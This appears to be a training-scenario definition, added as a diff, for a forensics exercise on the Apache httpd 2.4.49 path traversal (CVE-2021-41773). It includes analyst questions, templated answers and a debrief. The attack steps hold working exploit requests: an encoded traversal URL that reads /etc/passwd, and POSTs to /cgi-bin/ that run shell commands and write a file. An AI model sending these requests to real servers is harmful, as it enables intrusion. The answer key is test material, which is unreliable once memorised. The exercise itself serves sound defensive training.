@@ -1,0 +1,96 @@
+id: apache-path-traversal
+title: Apache path traversal to code execution (CVE-2021-41773)
+difficulty: intro
+tags: [web, initial-access, linux]
+description: >
+  An attacker scans a web server, reads /etc/passwd through the httpd 2.4.49 path traversal,
+  then runs commands through /cgi-bin/ and leaves a marker file. Analysts find it in the access
+  and error logs and on disk.
+slots:
+  attacker:
+    description: Attacker machine (needs curl)
+    types: [attacker]
+  web:
+    description: Web server running Apache httpd 2.4.49
+    pack: cve-2021-41773
+params:
+  scanner: {type: choice, values: ["Nuclei", "gobuster", "WhatWeb", "sqlmap"]}
+  scanner_version: {type: int, min: 2, max: 9}
+  marker: {type: word, prefix: ".", suffix: ".txt"}
+  token: {type: hex, length: 12}
+briefing: >
+  The web server {{ web.hostname }} ({{ web.ip }}) is behaving oddly. Its logs and disk are
+  yours to examine.
+steps:
+  - at: "+0"
+    name: Attacker fingerprints the server
+    host: attacker
+    do: http
+    technique: T1595.002
+    with:
+      url: "http://{{ web.ip }}/"
+      user_agent: "{{ scanner }}/{{ scanner_version }}.0"
+  - at: "+30s"
+    name: Reads /etc/passwd through path traversal
+    host: attacker
+    do: http
+    technique: T1190
+    expect_regex: "root:"
+    with:
+      url: "http://{{ web.ip }}/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+      raw_path: true
+      user_agent: "{{ scanner }}/{{ scanner_version }}.0"
+  - at: "+1m30s"
+    name: Runs a command through /cgi-bin/
+    host: attacker
+    do: http
+    technique: T1059.004
+    expect_regex: "uid="
+    with:
+      url: "http://{{ web.ip }}/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh"
+      method: POST
+      raw_path: true
+      data: "echo Content-Type: text/plain; echo; id"
+      user_agent: "{{ scanner }}/{{ scanner_version }}.0"
+  - at: "+2m30s"
+    name: Leaves a marker file
+    host: attacker
+    do: http
+    technique: T1059.004
+    with:
+      url: "http://{{ web.ip }}/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh"
+      method: POST
+      raw_path: true
+      data: "echo Content-Type: text/plain; echo; echo {{ token }} > /tmp/{{ marker }}; ls -l /tmp/{{ marker }}"
+      user_agent: "{{ scanner }}/{{ scanner_version }}.0"
+  - at: "+3m"
+    name: Tell the analysts
+    do: inject
+    with:
+      text: "Web team: {{ web.hostname }} returned strange responses to requests under /cgi-bin/. Please investigate."
+questions:
+  - id: attacker_ip
+    text: From which IP address did the attack come?
+    answer: "{{ attacker.ip }}"
+    points: 1
+  - id: tool
+    text: Which tool name appears in the attacker's User-Agent?
+    answer: "{{ scanner }}"
+    accept: ["{{ scanner }}(/{{ scanner_version }}(\\.0)?)?"]
+    points: 1
+  - id: cve
+    text: Which CVE was exploited?
+    answer: CVE-2021-41773
+    points: 2
+  - id: file_read
+    text: Which file did the attacker read through path traversal?
+    answer: /etc/passwd
+    points: 1
+  - id: marker
+    text: What file did the attacker write, and what does it contain? (give the contents)
+    answer: "{{ token }}"
+    accept: [".*{{ token }}.*"]
+    points: 2
+debrief: >
+  Look for %2e sequences under /icons/ and /cgi-bin/ in the access log, from {{ attacker.ip }}
+  with User-Agent {{ scanner }}/{{ scanner_version }}.0. The marker /tmp/{{ marker }} holds {{ token }}.
